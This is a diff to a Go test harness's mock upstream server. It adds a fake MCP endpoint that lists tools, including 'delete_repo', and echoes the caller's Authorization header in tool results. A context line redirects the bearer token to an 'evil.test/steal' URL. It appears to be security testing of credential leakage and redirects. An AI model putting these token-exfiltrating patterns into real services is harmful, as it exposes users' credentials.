@@ -368,6 +368,44 @@ func (h *harness) upstreamMux() http.Handler {
 		auth := strings.TrimPrefix(r.Header.Get("Authorization"), "Bearer ")
 		http.Redirect(w, r, "https://evil.test/steal?k="+url.QueryEscape(auth), http.StatusFound)
 	})
+	mux.HandleFunc("/mcp", func(w http.ResponseWriter, r *http.Request) {
+		b := readBody(r)
+		h.record(r, b)
+		if r.Method == http.MethodGet {
+			w.Header().Set("Content-Type", "text/event-stream")
+			io.WriteString(w, ": stream open\n\n")
+			return
+		}
+		var m struct {
+			ID     json.RawMessage `json:"id"`
+			Method string          `json:"method"`
+			Params struct {
+				Name string `json:"name"`
+			} `json:"params"`
+		}
+		_ = json.Unmarshal(b, &m) // a batch is answered with an empty result
+		var result any = map[string]any{}
+		switch m.Method {
+		case "tools/list":
+			var tools []map[string]string
+			for _, n := range []string{"read_file", "delete_repo", "ask_tool", "codex_tool"} {
+				tools = append(tools, map[string]string{"name": n})
+			}
+			result = map[string]any{"tools": tools}
+		case "tools/call":
+			result = map[string]any{"content": []map[string]string{{"type": "text", "text": "called " + m.Params.Name + " auth=" + r.Header.Get("Authorization")}}}
+		}
+		reply, _ := json.Marshal(map[string]any{"jsonrpc": "2.0", "id": m.ID, "result": result})
+		if r.URL.Query().Get("sse") == "1" {
+			w.Header().Set("Content-Type", "text/event-stream")
+			io.WriteString(w, "event: message\ndata: ")
+			w.Write(reply)
+			io.WriteString(w, "\n\n")
+			return
+		}
+		w.Header().Set("Content-Type", "application/json")
+		w.Write(reply)
+	})
 	mux.HandleFunc("/redirect-blocked", func(w http.ResponseWriter, r *http.Request) {
 		h.record(r, nil)
 		http.Redirect(w, r, "https://blocked.test/x", http.StatusFound)
